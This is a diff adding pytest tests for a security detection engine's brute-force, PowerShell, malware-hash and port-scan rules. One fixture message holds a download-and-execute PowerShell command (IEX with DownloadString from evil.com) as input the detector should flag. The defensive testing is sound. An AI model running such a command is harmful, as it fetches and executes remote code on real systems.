@@ -1,0 +1,162 @@
+import pytest
+from datetime import datetime, timezone, timedelta
+from app.models.event import LogEvent, EventSeverity
+from app.services.detection_engine import (
+    DetectionEngine,
+    DetectionContext,
+    BruteForceRule,
+    SuspiciousPowerShellRule,
+    MalwareHashRule,
+    PortScanRule,
+)
+
+
+@pytest.fixture
+def engine():
+    return DetectionEngine()
+
+
+@pytest.fixture
+def sample_event():
+    return LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="192.168.1.100",
+        destination_ip="10.0.0.1",
+        username="testuser",
+        event_type="authentication_failure",
+        severity=EventSeverity.INFO,
+        message="Authentication failed for user testuser",
+    )
+
+
+def test_brute_force_rule():
+    rule = BruteForceRule()
+    now = datetime.now(timezone.utc)
+    
+    # Create multiple failed login events
+    events = [
+        LogEvent(
+            timestamp=now - timedelta(minutes=i),
+            source_ip="attacker.com",
+            event_type="authentication_failure",
+            severity=EventSeverity.INFO,
+            message="Failed login",
+        )
+        for i in range(6)
+    ]
+    
+    context = DetectionContext(events)
+    current = events[0]
+    
+    result = rule.evaluate(current, context)
+    assert result is not None
+    assert result.rule_name == "brute_force_login"
+    assert result.risk_score > 50
+
+
+def test_suspicious_powershell_rule():
+    rule = SuspiciousPowerShellRule()
+    event = LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="10.0.0.50",
+        event_type="process_creation",
+        severity=EventSeverity.HIGH,
+        message="PowerShell.exe -Enc IEX(New-Object Net.WebClient).DownloadString('http://evil.com')",
+    )
+    
+    context = DetectionContext([event])
+    result = rule.evaluate(event, context)
+    
+    assert result is not None
+    assert result.rule_name == "suspicious_powershell"
+    assert result.risk_score > 50
+
+
+def test_malware_hash_rule():
+    rule = MalwareHashRule()
+    event = LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="10.0.0.100",
+        event_type="file_creation",
+        severity=EventSeverity.CRITICAL,
+        message="File hash: 44d88612fea8a8f36de82e1278abb02f detected",
+    )
+    
+    context = DetectionContext([event])
+    result = rule.evaluate(event, context)
+    
+    assert result is not None
+    assert result.rule_name == "malware_indicator"
+    assert result.risk_score > 90
+    assert result.severity.value == "critical"
+
+
+def test_port_scan_rule():
+    rule = PortScanRule()
+    now = datetime.now(timezone.utc)
+    
+    # Create connection attempts to multiple ports
+    events = [
+        LogEvent(
+            timestamp=now - timedelta(seconds=i*10),
+            source_ip="scanner.com",
+            destination_ip="target.com",
+            destination_port=1000 + i,
+            event_type="connection_attempt",
+            severity=EventSeverity.INFO,
+            message="Connection attempt",
+        )
+        for i in range(20)
+    ]
+    
+    context = DetectionContext(events)
+    current = events[0]
+    
+    result = rule.evaluate(current, context)
+    assert result is not None
+    assert result.rule_name == "port_scan"
+
+
+def test_engine_run(engine, sample_event):
+    context = DetectionContext([sample_event])
+    results = engine.run(sample_event, context)
+    
+    assert isinstance(results, list)
+    assert all(hasattr(r, 'rule_name') for r in results)
+    assert all(hasattr(r, 'risk_score') for r in results)
+
+
+def test_risk_score_computation(engine):
+    critical_event = LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="10.0.0.1",
+        event_type="test",
+        severity=EventSeverity.CRITICAL,
+        message="Test",
+    )
+    
+    score = engine.compute_risk_score(critical_event)
+    assert score > 50
+
+
+def test_internal_ip_lower_risk(engine):
+    internal_event = LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="10.0.0.1",
+        event_type="test",
+        severity=EventSeverity.CRITICAL,
+        message="Test",
+    )
+    
+    external_event = LogEvent(
+        timestamp=datetime.now(timezone.utc),
+        source_ip="203.0.113.50",
+        event_type="test",
+        severity=EventSeverity.CRITICAL,
+        message="Test",
+    )
+    
+    internal_score = engine.compute_risk_score(internal_event)
+    external_score = engine.compute_risk_score(external_event)
+    
+    assert internal_score < external_score
